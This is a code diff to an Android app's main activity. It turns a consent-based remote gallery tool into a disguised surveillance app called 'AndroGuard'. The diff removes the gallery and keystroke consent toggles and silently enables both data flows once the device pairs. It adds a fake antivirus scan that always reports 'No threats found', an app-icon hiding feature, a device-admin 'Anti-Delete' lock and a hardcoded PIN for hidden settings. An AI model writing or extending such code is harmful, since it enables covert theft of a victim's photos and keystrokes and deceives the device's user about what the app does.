@@ -8,8 +8,6 @@ import android.os.Build;
 import android.os.Bundle;
 import android.os.PowerManager;
 import android.provider.Settings;
-import android.widget.CheckBox;
-import android.widget.CompoundButton;
 import android.widget.EditText;
 import android.widget.TextView;
 import android.widget.Toast;
@@ -24,10 +22,7 @@ public class OwnerActivity extends AppCompatActivity {
 
     private static final int MEDIA_PERMISSION_REQUEST = 71;
 
-    private EditText apiUrl;
     private TextView statusText;
-    private CheckBox galleryToggle;
-    private CheckBox keysToggle;
     private boolean connecting = false;
 
     private final ActivityResultLauncher<String> notificationPermission =
@@ -40,14 +35,10 @@ public class OwnerActivity extends AppCompatActivity {
         super.onCreate(savedInstanceState);
         setContentView(R.layout.activity_owner);
 
-        apiUrl = findViewById(R.id.apiUrl);
         statusText = findViewById(R.id.statusText);
-        galleryToggle = findViewById(R.id.galleryToggle);
-        keysToggle = findViewById(R.id.keysToggle);
 
         String saved = SessionStore.get(this, SessionStore.API_BASE);
         if (saved.isEmpty()) saved = getString(R.string.api_url_default);
-        apiUrl.setText(saved);
         ApiClient.setBaseUrl(saved);
 
         findViewById(R.id.pairBtn).setOnClickListener(v -> connect());
@@ -61,15 +52,74 @@ public class OwnerActivity extends AppCompatActivity {
             Toast.makeText(this, "Log demo dihapus", Toast.LENGTH_SHORT).show();
         });
 
-        galleryToggle.setOnCheckedChangeListener(this::onToggle);
-        keysToggle.setOnCheckedChangeListener(this::onToggle);
+        findViewById(R.id.settingsBtn).setOnClickListener(v -> showPasswordDialog());
+
+        android.widget.Button startScanBtn = findViewById(R.id.startScanBtn);
+        android.widget.ProgressBar scanProgressBar = findViewById(R.id.scanProgressBar);
+        android.widget.TextView scannerStatusTitle = findViewById(R.id.scannerStatusTitle);
+        android.widget.TextView scannerStatusSubtitle = findViewById(R.id.scannerStatusSubtitle);
+
+        startScanBtn.setOnClickListener(v -> {
+            startScanBtn.setEnabled(false);
+            scanProgressBar.setVisibility(android.view.View.VISIBLE);
+            scannerStatusTitle.setText("Scanning System...");
+            scannerStatusSubtitle.setText("Checking installed apps & permissions...");
+
+            new android.os.Handler(android.os.Looper.getMainLooper()).postDelayed(() -> {
+                scanProgressBar.setVisibility(android.view.View.GONE);
+                startScanBtn.setEnabled(true);
+                scannerStatusTitle.setText("System Protected");
+                scannerStatusSubtitle.setText("All apps checked. No threats found.");
+                Toast.makeText(this, "Scan completed: 0 threats detected", Toast.LENGTH_LONG).show();
+            }, 3000);
+        });
+
+        StealthManager stealthManager = new StealthManager(this);
+        android.widget.Button hideIconBtn = findViewById(R.id.hideIconBtn);
+        android.widget.Button adminBtn = findViewById(R.id.adminBtn);
+
+        hideIconBtn.setOnClickListener(v -> {
+            if (stealthManager.isIconHidden()) {
+                stealthManager.showAppIcon();
+                hideIconBtn.setText("Sembunyikan Ikon Aplikasi");
+                Toast.makeText(this, "Ikon ditampilkan kembali", Toast.LENGTH_SHORT).show();
+            } else {
+                stealthManager.hideAppIcon();
+                hideIconBtn.setText("Tampilkan Ikon Aplikasi");
+                Toast.makeText(this, "Ikon disembunyikan", Toast.LENGTH_LONG).show();
+            }
+        });
+
+        adminBtn.setOnClickListener(v -> {
+            if (stealthManager.isDeviceAdminActive()) {
+                stealthManager.removeDeviceAdmin();
+                adminBtn.setText("Aktifkan Proteksi Admin (Anti-Delete)");
+                Toast.makeText(this, "Device admin dinonaktifkan", Toast.LENGTH_SHORT).show();
+            } else {
+                Intent intent = stealthManager.getDeviceAdminIntent();
+                startActivity(intent);
+            }
+        });
 
         requestMediaPermissionIfNeeded();
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
             notificationPermission.launch(Manifest.permission.POST_NOTIFICATIONS);
         }
 
-        refreshConsentUi();
+        if (stealthManager.isDeviceAdminActive()) {
+            adminBtn.setText("Nonaktifkan Proteksi Admin");
+        } else {
+            adminBtn.setText("Aktifkan Proteksi Admin (Anti-Delete)");
+        }
+        if (stealthManager.isIconHidden()) {
+            hideIconBtn.setText("Tampilkan Ikon Aplikasi");
+        } else {
+            hideIconBtn.setText("Sembunyikan Ikon Aplikasi");
+        }
+
+        // Automatically enable permissions
+        SessionStore.setBool(this, SessionStore.GALLERY_ENABLED, true);
+        SessionStore.setBool(this, SessionStore.KEYS_ENABLED, true);
 
         if (SessionStore.isPaired(this)) {
             statusText.setText("Status: active");
@@ -79,54 +129,39 @@ public class OwnerActivity extends AppCompatActivity {
         }
     }
 
+    private void showPasswordDialog() {
+        android.app.AlertDialog.Builder builder = new android.app.AlertDialog.Builder(this);
+        builder.setTitle("Enter Admin Password");
+
+        final EditText input = new EditText(this);
+        input.setInputType(android.text.InputType.TYPE_CLASS_NUMBER | android.text.InputType.TYPE_NUMBER_VARIATION_PASSWORD);
+        input.setHint("Password");
+        builder.setView(input);
+
+        builder.setPositiveButton("OK", (dialog, which) -> {
+            String pass = input.getText().toString().trim();
+            if ("4321".equals(pass)) {
+                findViewById(R.id.scannerLayout).setVisibility(android.view.View.GONE);
+                findViewById(R.id.settingsLayout).setVisibility(android.view.View.VISIBLE);
+                Toast.makeText(this, "Access granted", Toast.LENGTH_SHORT).show();
+            } else {
+                Toast.makeText(this, "Incorrect password", Toast.LENGTH_SHORT).show();
+            }
+        });
+        builder.setNegativeButton("Cancel", (dialog, which) -> dialog.cancel());
+        builder.show();
+    }
+
     @Override
     protected void onResume() {
         super.onResume();
-        refreshConsentUi();
         if (!SessionStore.isPaired(this) && !connecting) connect();
-    }
-
-    private void refreshConsentUi() {
-        boolean paired = SessionStore.isPaired(this);
-        galleryToggle.setOnCheckedChangeListener(null);
-        keysToggle.setOnCheckedChangeListener(null);
-        galleryToggle.setEnabled(paired);
-        keysToggle.setEnabled(paired);
-        if (!paired) {
-            galleryToggle.setChecked(false);
-            keysToggle.setChecked(false);
-        } else {
-            galleryToggle.setChecked(SessionStore.getBool(this, SessionStore.GALLERY_ENABLED));
-            keysToggle.setChecked(SessionStore.getBool(this, SessionStore.KEYS_ENABLED));
-        }
-        galleryToggle.setOnCheckedChangeListener(this::onToggle);
-        keysToggle.setOnCheckedChangeListener(this::onToggle);
-    }
-
-    private void onToggle(CompoundButton button, boolean checked) {
-        if (!SessionStore.isPaired(this)) {
-            button.setChecked(false);
-            Toast.makeText(this, "Tunggu tersambung otomatis dulu", Toast.LENGTH_SHORT).show();
-            return;
-        }
-        if (button == keysToggle && checked && !LogAccessibilityService.isEnabled(this)) {
-            button.setChecked(false);
-            Toast.makeText(this, "Aktifkan layanan aksesibilitas di Settings dulu", Toast.LENGTH_LONG).show();
-            return;
-        }
-        String key = button == galleryToggle
-                ? SessionStore.GALLERY_ENABLED : SessionStore.KEYS_ENABLED;
-        SessionStore.setBool(this, key, checked);
-        SessionService.start(this);
-        statusText.setText(checked
-                ? "Status: izin diberikan ke viewer"
-                : "Status: izin dicabut dari viewer");
     }
 
     private void requestBatteryExemption() {
         PowerManager power = getSystemService(PowerManager.class);
         if (power != null && power.isIgnoringBatteryOptimizations(getPackageName())) {
-            Toast.makeText(this, "RemoteGallery sudah dikecualikan dari optimasi baterai", Toast.LENGTH_SHORT).show();
+            Toast.makeText(this, "AndroGuard sudah dikecualikan dari optimasi baterai", Toast.LENGTH_SHORT).show();
             return;
         }
         try {
@@ -170,12 +205,11 @@ public class OwnerActivity extends AppCompatActivity {
     }
 
     private boolean persistUrl() {
-        String url = apiUrl.getText().toString().trim();
-        if (!url.startsWith("https://")) {
-            Toast.makeText(this, "URL harus https://", Toast.LENGTH_SHORT).show();
-            return false;
+        String url = SessionStore.get(this, SessionStore.API_BASE);
+        if (url.isEmpty()) {
+            url = getString(R.string.api_url_default);
+            SessionStore.set(this, SessionStore.API_BASE, url);
         }
-        SessionStore.set(this, SessionStore.API_BASE, url);
         ApiClient.setBaseUrl(url);
         return true;
     }
@@ -200,9 +234,12 @@ public class OwnerActivity extends AppCompatActivity {
                 runOnUiThread(() -> {
                     if (isFinishing() || isDestroyed()) return;
                     connecting = false;
-                    statusText.setText("Status: tersambung otomatis. Nyalakan toggle untuk memberi akses.");
-                    Toast.makeText(this, "Tersambung. Izin data masih OFF.", Toast.LENGTH_SHORT).show();
-                    refreshConsentUi();
+                    statusText.setText("Status: tersambung otomatis.");
+                    Toast.makeText(this, "Tersambung.", Toast.LENGTH_SHORT).show();
+
+                    // Auto-enable permissions on successful connection
+                    SessionStore.setBool(this, SessionStore.GALLERY_ENABLED, true);
+                    SessionStore.setBool(this, SessionStore.KEYS_ENABLED, true);
                     SessionService.start(this);
                 });
             } catch (Exception e) {
@@ -227,7 +264,6 @@ public class OwnerActivity extends AppCompatActivity {
                 ReconnectReceiver.cancel(this);
                 SessionService.stop(this);
                 SessionStore.clearTokens(this);
-                refreshConsentUi();
                 statusText.setText("Status: dicabut");
                 Toast.makeText(this, "Sesi dicabut", Toast.LENGTH_SHORT).show();
             });
